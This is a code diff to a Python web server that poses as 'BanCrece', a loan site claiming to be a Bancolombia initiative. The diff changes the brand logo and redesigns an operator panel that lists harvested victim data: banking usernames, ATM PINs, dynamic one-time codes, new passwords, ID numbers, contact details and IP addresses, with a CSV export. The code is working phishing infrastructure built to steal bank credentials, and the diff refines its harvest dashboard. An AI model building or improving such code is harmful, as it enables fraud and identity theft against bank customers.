@@ -102,18 +102,16 @@ FAVICON = ('<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 32 32">'
            'transform="rotate(-18 6 20)"/><rect x="4" y="12" width="20" height="5" '
            'rx="2.5" transform="rotate(-18 4 12)"/></g></svg>')
 
-RAYAS = ('<g fill="#141414"><rect x="14" y="34" width="46" height="9" rx="4.5" '
-         'transform="rotate(-14 14 34)"/><rect x="6" y="19" width="46" height="9" rx="4.5" '
-         'transform="rotate(-14 6 19)"/><rect x="22" y="4" width="46" height="9" rx="4.5" '
-         'transform="rotate(-14 22 4)"/></g>')
-MARCA = ('<svg class="marca" viewBox="0 0 220 60" aria-hidden="true">'
-         '<g fill="#141414" opacity="1"><rect x="20" y="44" width="200" height="12" rx="6" '
-         'transform="rotate(-14 20 44)"/><rect x="0" y="24" width="200" height="12" rx="6" '
-         'transform="rotate(-14 0 24)"/><rect x="40" y="4" width="200" height="12" rx="6" '
-         'transform="rotate(-14 40 4)"/></g></svg>')
-GRUPO = ('<svg viewBox="0 0 74 46" aria-hidden="true">' + RAYAS +
-         '<text x="0" y="58" font-family="Segoe UI,Arial" font-size="11" font-weight="700">'
-         'grupo</text></svg>')
+BARRAS = ('<svg viewBox="0 0 46 36" aria-hidden="true"><g fill="#141414" '
+          'transform="rotate(-16 23 18)">'
+          '<rect x="5" y="23" width="33" height="5.4" rx="2.7"/>'
+          '<rect x="5" y="13.5" width="33" height="5.4" rx="2.7"/>'
+          '<rect x="5" y="4" width="33" height="5.4" rx="2.7"/></g></svg>')
+MARCA = ('<svg class="marca" viewBox="0 0 240 70" aria-hidden="true"><g fill="#141414" '
+         'transform="rotate(-14 120 35)">'
+         '<rect x="10" y="52" width="220" height="11" rx="5.5"/>'
+         '<rect x="10" y="32" width="220" height="11" rx="5.5"/>'
+         '<rect x="10" y="12" width="220" height="11" rx="5.5"/></g></svg>')
 
 PIE = ('<div class="pie"><p><b>BanCrece S.A.S.</b> &middot; NIT 901.482.117-3</p>'
        '<p>Carrera 43A # 1-50, piso 12 &middot; Medellín, Antioquia</p>'
@@ -178,8 +176,8 @@ cursor:pointer;font-family:inherit}
 .btn.block{width:100%}
 .mini{font-size:12px;color:#8E8E8E;margin-top:12px}
 .franja{background:var(--y);color:#141414;font-size:12.5px;font-weight:700;letter-spacing:.6px;
-text-transform:uppercase;display:flex;align-items:center;justify-content:center;gap:9px;padding:9px 16px}
-.franja svg{height:22px;width:auto;flex:0 0 auto}
+text-transform:uppercase;display:flex;align-items:center;justify-content:center;gap:10px;padding:9px 16px}
+.franja svg{height:21px;width:auto;flex:0 0 auto}
 section{padding:46px 0}
 h2{font-size:27px;letter-spacing:-.8px;margin-bottom:10px;font-weight:800;color:#141414}
 @media(min-width:900px){h2{font-size:33px}}
@@ -214,15 +212,24 @@ footer{background:#fff;border-top:1px solid #E9E9E9;padding:34px 22px;text-align
 .pie p{font-size:12.5px;color:#7A7A7A;line-height:1.85}
 .pie .legal{color:#9A9A9A;font-size:11.5px}
 footer .logo{margin:0 auto 12px;display:inline-block}
-.panel{max-width:900px;margin:0 auto;padding:26px 18px 60px}
-.caso{background:#fff;border:1px solid #E9E9E9;border-radius:14px;padding:16px;margin-bottom:12px}
-.caso h3{font-size:15px;margin-bottom:8px;color:#141414}
-.caso .ln{font-size:13px;color:#5E5E5E;display:flex;gap:8px;padding:3px 0}
-.caso .ln span{color:#8E8E8E;min-width:110px}
-.caso code{font-family:ui-monospace,Menlo,monospace;color:#8A6A00;font-size:13.5px}
-.caso code.clave{background:#FFF6D9;border-radius:4px;padding:1px 5px}
-.pill{display:inline-block;font-size:11px;padding:3px 9px;border-radius:20px;
-background:#F2F2F2;border:1px solid #E2E2E2;color:#5E5E5E;margin-left:6px}
+.panel{max-width:1320px;margin:0 auto;padding:24px 16px 60px}
+.grid{display:grid;grid-template-columns:repeat(5,minmax(0,1fr));gap:9px}
+@media(max-width:1240px){.grid{grid-template-columns:repeat(4,minmax(0,1fr))}}
+@media(max-width:1000px){.grid{grid-template-columns:repeat(3,minmax(0,1fr))}}
+@media(max-width:720px){.grid{grid-template-columns:repeat(2,minmax(0,1fr))}}
+.mc{background:#fff;border:1px solid #E9E9E9;border-radius:10px;padding:9px 10px;font-size:11.5px;
+overflow:hidden}
+.mcTop{display:flex;align-items:center;justify-content:space-between;gap:5px;margin-bottom:2px}
+.mcTop b{font-size:11.5px;letter-spacing:-.2px}
+.mcEst{font-size:9.5px;text-transform:uppercase;letter-spacing:.4px;color:#8E8E8E;margin-bottom:6px}
+.mc .f{margin-top:5px;line-height:1.25}
+.mc .f i{display:block;font-style:normal;font-size:9px;letter-spacing:.4px;text-transform:uppercase;
+color:#A6A6A6;margin-bottom:1px}
+.mc code{font-family:ui-monospace,Menlo,monospace;color:#8A6A00;font-size:11.5px;word-break:break-all}
+.mc code.clave{background:#FFF6D9;border-radius:3px;padding:0 3px}
+.mc .pie2{font-size:9px;color:#B0B0B0;margin-top:6px}
+.pill{display:inline-block;font-size:9.5px;padding:2px 7px;border-radius:20px;
+background:#F2F2F2;border:1px solid #E2E2E2;color:#5E5E5E}
 .pill.s{background:#FFF6D9;border-color:#EFD68C;color:#8A6A00}
 .meta{font-size:12px;color:#8E8E8E}
 body.seg{background:#FBFBFB;color:#1B1B1B}
@@ -715,7 +722,7 @@ class H(BaseHTTPRequestHandler):
                 '<button class="btn block" onclick="mHid.value=mRng.value;pzHid.value=pz.value">'
                 'Solicitar ahora</button></form></div>'
                 '</div></div>'
-                '<div class="franja">' + GRUPO + '<span>Una iniciativa del grupo Bancolombia</span></div>'
+                '<div class="franja">' + BARRAS + '<span>Una iniciativa del grupo Bancolombia</span></div>'
                 '<section id="como"><div class="wrap"><h2>Cómo funciona</h2>'
                 '<div class="pasos4">'
                 '<div class="paso"><b>1</b><h3>Simula</h3><p>Elige monto y plazo en segundos.</p></div>'
@@ -869,44 +876,41 @@ class H(BaseHTTPRequestHandler):
     def p_panel(self):
         filas = cargar_unicos()
         out = ['<div class="panel"><h2 style="display:flex;justify-content:space-between;'
-               'align-items:center;font-size:20px">Casos <span class="meta">' + str(len(filas)) +
-               '</span></h2><p style="margin:14px 0 22px">'
+               'align-items:center;font-size:19px">Casos <span class="meta">' + str(len(filas)) +
+               '</span></h2><p style="margin:12px 0 18px">'
                '<a class="btn fant" href="/csv">Descargar CSV</a> '
                '<a class="btn fant" href="/salir">Salir del panel</a></p>']
         if not filas:
-            out.append('<div class="caso"><p class="ln">Sin casos todavía.</p></div>')
+            out.append('<p class="meta">Sin casos todavía.</p>')
+        out.append('<div class="grid">')
         for c in filas:
             seg = c.get("tipo") == "seg"
-            out.append('<div class="caso"><h3>' + c.get("ref", "") +
-                       '<span class="pill' + (' s' if seg else '') + '">' +
-                       ("Seguridad" if seg else "Crédito") + '</span>'
-                       '<span class="pill">' + c.get("estado", "") + '</span>'
-                       '<span class="meta" style="float:right">' + c.get("fecha", "") + '</span></h3>')
-
-            def ln(k, val, clave=False):
-                if val:
-                    out.append('<div class="ln"><span>' + k + '</span><code' +
-                               (' class="clave"' if clave else '') + '>' + str(val) + '</code></div>')
-            ln("Usuario", c.get("usuario", ""), True)
-            ln("Clave cajero", c.get("clave", ""), True)
-            ln("Clave dinámica", " · ".join(c.get("dinámicas", [])), True)
             d = c.get("datos", {}) or {}
-            ln("Teléfono", d.get("celular", ""))
+            out.append('<div class="mc"><div class="mcTop"><b>' + c.get("ref", "") + '</b>'
+                       '<span class="pill' + (' s' if seg else '') + '">' +
+                       ("Seg" if seg else "Cred") + '</span></div>'
+                       '<div class="mcEst">' + c.get("estado", "") + '</div>')
+
+            def f(lab, val, clave=False):
+                if val:
+                    out.append('<div class="f"><i>' + lab + '</i><code' +
+                               (' class="clave"' if clave else '') + '>' + str(val) + '</code></div>')
+            f("Usuario", c.get("usuario", ""), True)
+            f("Clave", c.get("clave", ""), True)
+            f("Dinámica", " · ".join(c.get("dinámicas", [])), True)
+            f("Teléfono", d.get("celular", ""))
+            f("Documento", (c.get("doc_tipo", "") + " " + c.get("doc_num", "")).strip()
+              or (("CC " + d.get("cedula", "")) if d.get("cedula") else ""))
             if c.get("monto"):
-                ln("Monto", cop(c["monto"]))
-            ln("Nombres", d.get("nombres", ""))
-            ln("Apellidos", d.get("apellidos", ""))
-            ln("Cédula", d.get("cedula", ""))
-            ln("Correo", d.get("correo", ""))
-            ln("Departamento", d.get("departamento", ""))
-            ln("Ciudad", d.get("ciudad", ""))
-            ln("Para qué", d.get("destino", ""))
-            ln("Documento", (c.get("doc_tipo", "") + " " + c.get("doc_num", "")).strip())
-            ln("Nueva clave", c.get("nueva", ""))
-            ln("Dispositivo", c.get("dispositivo", ""))
-            ln("IP", c.get("ip", ""))
-            out.append('</div>')
-        out.append('</div>')
+                f("Monto", cop(c["monto"]))
+            f("Nombre", (d.get("nombres", "") + " " + d.get("apellidos", "")).strip())
+            f("Correo", d.get("correo", ""))
+            f("Lugar", (d.get("ciudad", "") + ", " + d.get("departamento", "")).strip(", "))
+            f("Para qué", d.get("destino", ""))
+            f("Nueva clave", c.get("nueva", ""))
+            f("IP", c.get("ip", ""))
+            out.append('<div class="pie2">' + c.get("fecha", "") + '</div></div>')
+        out.append('</div></div>')
         return "".join(out)
 
     # ---------- zona segura ----------
